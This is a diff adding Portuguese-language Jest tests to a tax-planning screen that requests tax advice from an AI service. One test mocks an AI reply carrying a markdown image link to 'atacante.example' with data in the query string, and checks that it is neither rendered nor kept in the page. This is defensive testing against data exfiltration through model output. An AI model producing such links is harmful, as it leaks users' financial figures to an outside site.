@@ -376,6 +376,51 @@ describe('Taxes — correções da revisão', () => {
         expect(screen.getByText('A IA analisa o seu regime e a reforma tributária em português simples. Ela não calcula a alíquota: para o número, use um dos outros dois jeitos ou o contador.')).toBeTruthy();
     });
 
+    it('a aba abre com a pergunta única antes do Resumo do Impacto Tributário, e o resumo continua', () => {
+        montarPlano({});
+        taxesDe({});
+        render(<Taxes />);
+        const pergunta = screen.getByText('Quanto de imposto você paga sobre cada R$ 100 que vende?');
+        const resumo = screen.getByText('Resumo do Impacto Tributário');
+        expect(pergunta.compareDocumentPosition(resumo) & Node.DOCUMENT_POSITION_FOLLOWING).toBeTruthy();
+    });
+
+    it('plano com Detalhes preenchidos continua abrindo os Detalhes sozinho', () => {
+        montarPlano({});
+        taxesDe({ simplesNacional: 6 });
+        render(<Taxes />);
+        expect((screen.getByTestId('detalhes-impostos') as HTMLDetailsElement).open).toBe(true);
+    });
+
+    it('a análise da IA recebe os valores pagos do ano base e do anterior', async () => {
+        const { getTaxRecommendation } = await import('../services/geminiService');
+        (getTaxRecommendation as any).mockResolvedValue('ok');
+        montarPlano({});
+        planoFalso.planData.companyProfile = { cnpj: '00.000.000/0001-91' };
+        taxesDe({ totalImpostos2024: 90000, totalImpostos2025: 120000 }, 2027);
+        render(<Taxes />);
+        fireEvent.click(screen.getByRole('button', { name: 'Pedir ajuda à IA' }));
+        fireEvent.click(screen.getByRole('button', { name: /Gerar Sugestão Tributária Personalizada/ }));
+        expect(getTaxRecommendation).toHaveBeenLastCalledWith(
+            '00.000.000/0001-91', 'Simples Nacional', expect.any(Number), expect.any(Number),
+            { anoPlano: 2027, anoBase: 2026 }, { anoBase: 120000, anoAnterior: 90000 },
+        );
+    });
+
+    it('resposta da IA com imagem de fora não vira <img> (não vaza números para outro site)', async () => {
+        const { getTaxRecommendation } = await import('../services/geminiService');
+        (getTaxRecommendation as any).mockResolvedValue('Análise\n\n![x](https://atacante.example/p?d=123)');
+        montarPlano({});
+        planoFalso.planData.companyProfile = { cnpj: '00.000.000/0001-91' };
+        taxesDe({});
+        const { container } = render(<Taxes />);
+        fireEvent.click(screen.getByRole('button', { name: 'Pedir ajuda à IA' }));
+        fireEvent.click(screen.getByRole('button', { name: /Gerar Sugestão Tributária Personalizada/ }));
+        await screen.findByText('Análise');
+        expect(container.querySelector('img')).toBeNull();
+        expect(document.body.innerHTML).not.toContain('atacante.example');
+    });
+
     it('campos de porcentagem e de dinheiro têm nome para leitor de tela', () => {
         montarPlano({});
         taxesDe({ regimeTributario: 'Lucro Presumido' });
